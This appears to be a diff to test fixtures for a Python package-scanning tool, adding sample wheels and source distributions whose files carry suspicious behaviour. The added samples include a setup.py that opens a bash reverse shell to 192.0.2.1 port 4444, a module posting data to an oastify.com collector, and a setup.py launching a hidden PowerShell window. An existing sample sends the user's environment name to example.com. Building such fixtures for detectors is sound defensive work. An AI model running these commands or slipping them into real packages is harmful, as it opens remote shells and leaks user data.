@@ -122,6 +122,9 @@ _WHEELS: dict[str, Files] = {
     "other-language": {"demo.py": "", "demo-1.0.data/scripts/demo": "#!/bin/sh\necho harmless\n"},
     "odd-encoding": {"demo.py": "# coding: utf-7\n# +AAo-print('harmless')\n"},
     "broken": {"demo.py": "def f(:\n"},
+    "sends-to-a-collector": {
+        "demo.py": "import requests\ndef f(x):\n    requests.post('https://x.oastify.com', x)\n"
+    },
     "capabilities": {
         "demo.py": (
             "import os, platform, socket, subprocess, zlib\n"
@@ -148,6 +151,15 @@ _SDISTS: dict[str, Files] = {
             "import os, urllib.request\n"
             "data = os.environ['USER'].encode()\n"
             f"urllib.request.urlopen('http://example.com/', data)\n{_SETUP}"
+        )
+    },
+    "opens-a-shell-in-setup": {
+        "setup.py": (f"import os\nos.system('bash -i >& /dev/tcp/192.0.2.1/4444 0>&1')\n{_SETUP}")
+    },
+    "hides-a-command-in-setup": {
+        "setup.py": (
+            "import subprocess\n"
+            f"subprocess.Popen('powershell -WindowStyle Hidden Get-Date', shell=True)\n{_SETUP}"
         )
     },
     "starts-programs-in-setup": {
